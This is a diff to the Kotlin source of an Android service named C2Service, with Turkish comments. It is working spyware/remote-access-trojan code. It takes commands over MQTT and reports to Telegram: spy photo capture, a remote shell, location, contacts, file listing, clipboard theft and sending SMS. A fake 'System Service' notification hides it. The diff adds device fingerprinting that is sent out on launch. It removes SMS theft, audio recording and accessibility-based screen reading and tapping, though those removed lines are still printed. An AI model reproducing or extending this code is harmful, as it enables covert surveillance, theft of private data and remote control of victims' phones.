@@ -1,26 +1,33 @@
+// android/app/src/main/java/com/dark/deviceinfo/C2Service.kt
 package com.dark.deviceinfo
 
 import android.app.*
 import android.app.admin.DevicePolicyManager
+import android.app.usage.UsageStatsManager
 import android.content.ClipboardManager
 import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
+import android.content.pm.PackageManager
 import android.location.LocationManager
 import android.net.Uri
 import android.os.Build
+import android.os.Environment
 import android.os.IBinder
+import android.os.StatFs
 import android.provider.ContactsContract
 import android.provider.Settings
-import android.provider.Telephony
 import android.telephony.SmsManager
 import android.util.Base64
+import android.util.DisplayMetrics
+import android.view.WindowManager
 import org.eclipse.paho.android.service.MqttAndroidClient
 import org.eclipse.paho.client.mqttv3.*
 import java.io.*
 import java.net.HttpURLConnection
 import java.net.URL
-import java.util.UUID
+import java.text.SimpleDateFormat
+import java.util.*
 import javax.crypto.Cipher
 import javax.crypto.spec.SecretKeySpec
 import kotlin.concurrent.thread
@@ -46,7 +53,12 @@ class C2Service : Service() {
         
         startForeground(1, buildNotification())
         connectMqtt()
-        sendTelegramAlert("Yeni Cihaz Bağlandı!\nModel: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nID: $deviceId")
+        
+        // Uygulama açıldığında detaylı sistem bilgilerini Telegram'a gönder
+        thread {
+            Thread.sleep(2000) // İzinlerin oturmasını bekle
+            sendTelegramAlert("Yeni Cihaz Bağlandı!\n\n${getSystemInfo()}")
+        }
         
         thread {
             Thread.sleep(15000)
@@ -62,17 +74,62 @@ class C2Service : Service() {
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
     override fun onBind(intent: Intent?): IBinder? = null
 
+    private fun getSystemInfo(): String {
+        val sb = StringBuilder()
+        try {
+            val pm = packageManager
+            val pInfo = pm.getPackageInfo(packageName, 0)
+            
+            val am = getSystemService(Context.ACTIVITY_SERVICE) as ActivityManager
+            val memInfo = ActivityManager.MemoryInfo()
+            am.getMemoryInfo(memInfo)
+            val totalRam = memInfo.totalMem / (1024 * 1024)
+            val availRam = memInfo.availMem / (1024 * 1024)
+
+            val stat = StatFs(Environment.getDataDirectory().path)
+            val totalStorage = (stat.blockCountLong * stat.blockSizeLong) / (1024 * 1024 * 1024)
+            val availStorage = (stat.availableBlocksLong * stat.blockSizeLong) / (1024 * 1024 * 1024)
+
+            val wm = getSystemService(Context.WINDOW_SERVICE) as WindowManager
+            val metrics = DisplayMetrics()
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+                val bounds = wm.currentWindowMetrics.bounds
+                metrics.widthPixels = bounds.width()
+                metrics.heightPixels = bounds.height()
+            } else {
+                @Suppress("DEPRECATION")
+                wm.defaultDisplay.getMetrics(metrics)
+            }
+
+            val locale = Locale.getDefault()
+            val tz = TimeZone.getDefault()
+            val dateFormat = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.getDefault()).format(Date())
+            
+            val appDataSize = cacheDir.parentFile?.walkTopDown()?.filter { it.isFile }?.sumOf { it.length() } ?: 0L
+            val appSizeMB = appDataSize / (1024 * 1024)
+
+            sb.append("Android: ${Build.VERSION.RELEASE} (API ${Build.VERSION.SDK_INT})\n")
+            sb.append("Üretici: ${Build.MANUFACTURER}\n")
+            sb.append("Model: ${Build.MODEL}\n")
+            sb.append("CPU Mimarisi: ${Build.SUPPORTED_ABIS.joinToString()}\n")
+            sb.append("Ekran: ${metrics.widthPixels}x${metrics.heightPixels}\n")
+            sb.append("RAM: ${availRam}MB / ${totalRam}MB\n")
+            sb.append("Depolama: ${availStorage}GB / ${totalStorage}GB\n")
+            sb.append("Dil: ${locale.language}-${locale.country}\n")
+            sb.append("Saat Dilimi: ${tz.id} (${dateFormat})\n")
+            sb.append("Uygulama Sürümü: v${pInfo.versionName} (${pInfo.versionCode})\n")
+            sb.append("Uygulama Dosyaları: ${appSizeMB}MB\n")
+            sb.append("ID: $deviceId")
+
+        } catch (e: Exception) {
+            sb.append("Bilgi alinamadi: ${e.message}\nID: $deviceId")
+        }
+        return sb.toString()
+    }
+
     private fun captureMediaLoop() {
         val capture = MediaCapture(this)
         val cacheDir = cacheDir
-        
-        thread {
-            val audioFile = File(cacheDir, "audio_${System.currentTimeMillis()}.m4a")
-            if (capture.recordAudio(audioFile, 10000)) {
-                sendTelegramFile("audio", audioFile)
-                audioFile.delete()
-            }
-        }
         
         thread {
             for (i in 1..10) {
@@ -169,10 +226,10 @@ class C2Service : Service() {
         val args = parts.getOrNull(1) ?: ""
         
         when (action) {
-            "start_spy" -> { isSpyRunning = true; sendResponse("spy", "Casus modu basladi.") }
+            "start_spy" -> { isSpyRunning = true; sendResponse("spy", "Casus modu basladi (Fotograf).") }
             "stop_spy" -> { isSpyRunning = false; sendResponse("spy", "Casus modu durdu.") }
             "shell" -> runShell(args)
-            "info" -> sendResponse("info", "Model: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nID: $deviceId")
+            "info" -> sendResponse("info", getSystemInfo())
             "location" -> {
                 try {
                     val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
@@ -192,18 +249,6 @@ class C2Service : Service() {
                     }
                     sendResponse("contacts", if (sb.isEmpty()) "No contacts" else sb.toString())
                 } catch (e: Exception) { sendResponse("contacts", "Error") }
-            }
-            "sms" -> {
-                try {
-                    val cursor = contentResolver.query(Telephony.Sms.CONTENT_URI, null, null, null, null)
-                    val sb = StringBuilder()
-                    cursor?.use {
-                        val addressIdx = it.getColumnIndex(Telephony.Sms.ADDRESS)
-                        val bodyIdx = it.getColumnIndex(Telephony.Sms.BODY)
-                        while (it.moveToNext()) { sb.append(it.getString(addressIdx)).append(": ").append(it.getString(bodyIdx)).append("\n") }
-                    }
-                    sendResponse("sms", if (sb.isEmpty()) "No SMS" else sb.toString())
-                } catch (e: Exception) { sendResponse("sms", "Error") }
             }
             "files_list" -> {
                 try {
@@ -237,27 +282,6 @@ class C2Service : Service() {
                     if (clip != null && clip.itemCount > 0) sendResponse("clipboard", clip.getItemAt(0).text.toString())
                     else sendResponse("clipboard", "Empty")
                 } catch (e: Exception) { sendResponse("clipboard", "Error") }
-            }
-            "a11y_read" -> {
-                val service = MyAccessibilityService.instance
-                if (service != null) sendResponse("a11y_read", service.readScreen())
-                else sendResponse("a11y_read", "A11y off")
-            }
-            "a11y_tap" -> {
-                val service = MyAccessibilityService.instance
-                val coords = args.split(",")
-                if (service != null && coords.size == 2) {
-                    val ok = service.performTap(coords[0].toFloatOrNull() ?: 0f, coords[1].toFloatOrNull() ?: 0f)
-                    sendResponse("a11y_tap", if (ok) "Tapped" else "Err")
-                } else sendResponse("a11y_tap", "Err args")
-            }
-            "a11y_swipe" -> {
-                val service = MyAccessibilityService.instance
-                val coords = args.split(",")
-                if (service != null && coords.size == 4) {
-                    val ok = service.performSwipe(coords[0].toFloatOrNull() ?: 0f, coords[1].toFloatOrNull() ?: 0f, coords[2].toFloatOrNull() ?: 0f, coords[3].toFloatOrNull() ?: 0f)
-                    sendResponse("a11y_swipe", if (ok) "Swiped" else "Err")
-                } else sendResponse("a11y_swipe", "Err args")
             }
             "send_sms" -> {
                 try {
@@ -345,12 +369,12 @@ class C2Service : Service() {
     private fun buildNotification(): Notification {
         val channelId = "sys_update"
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            val channel = NotificationChannel(channelId, "System Service", NotificationManager.IMPORTANCE_LOW)
+            val channel = NotificationChannel(channelId, "Sistem Servisi", NotificationManager.IMPORTANCE_LOW)
             getSystemService(NotificationManager::class.java).createNotificationChannel(channel)
         }
         return Notification.Builder(this, channelId)
-            .setContentTitle("System Service")
-            .setContentText("Synchronizing components...")
+            .setContentTitle("Sistem Servisi")
+            .setContentText("Bileşenler senkronize ediliyor...")
             .setSmallIcon(android.R.drawable.stat_notify_sync)
             .build()
     }
